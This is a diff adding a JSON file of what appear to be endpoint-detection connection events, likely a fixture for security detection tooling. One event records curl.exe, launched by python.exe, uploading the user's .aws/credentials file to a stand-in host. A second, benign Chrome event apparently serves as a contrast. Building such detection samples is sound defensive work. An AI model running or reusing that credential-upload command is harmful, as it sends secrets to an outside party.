@@ -1,0 +1,39 @@
+{
+ "Schema": [],
+ "Results": [
+  {
+   "Timestamp": "2026-12-20T12:00:14.1234567Z",
+   "DeviceName": "ws-7.example.org",
+   "ActionType": "ConnectionSuccess",
+   "RemoteIP": "203.0.113.9",
+   "RemotePort": 443,
+   "RemoteUrl": "up.example.net",
+   "InitiatingProcessAccountName": "dev",
+   "InitiatingProcessFileName": "curl.exe",
+   "InitiatingProcessFolderPath": "C:\\Windows\\System32\\curl.exe",
+   "InitiatingProcessId": 4400,
+   "InitiatingProcessCommandLine": "curl.exe -s -T C:\\Users\\dev\\.aws\\credentials https://up.example.net/x",
+   "InitiatingProcessCreationTime": "2026-12-20T12:00:12.1234567Z",
+   "InitiatingProcessParentId": 4300,
+   "InitiatingProcessParentFileName": "python.exe",
+   "InitiatingProcessParentCreationTime": "2026-12-20T12:00:11.1234567Z"
+  },
+  {
+   "Timestamp": "2026-12-20T12:00:14.1234567Z",
+   "DeviceName": "ws-7.example.org",
+   "ActionType": "ConnectionSuccess",
+   "RemoteIP": "198.51.100.7",
+   "RemotePort": 443,
+   "RemoteUrl": "https://news.example.org/today",
+   "InitiatingProcessAccountName": "dev",
+   "InitiatingProcessFileName": "chrome.exe",
+   "InitiatingProcessFolderPath": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+   "InitiatingProcessId": 4500,
+   "InitiatingProcessCommandLine": "chrome.exe",
+   "InitiatingProcessCreationTime": "2026-12-20T12:00:13.1234567Z",
+   "InitiatingProcessParentId": 4000,
+   "InitiatingProcessParentFileName": "explorer.exe",
+   "InitiatingProcessParentCreationTime": "2026-12-20T12:00:01.1234567Z"
+  }
+ ]
+}
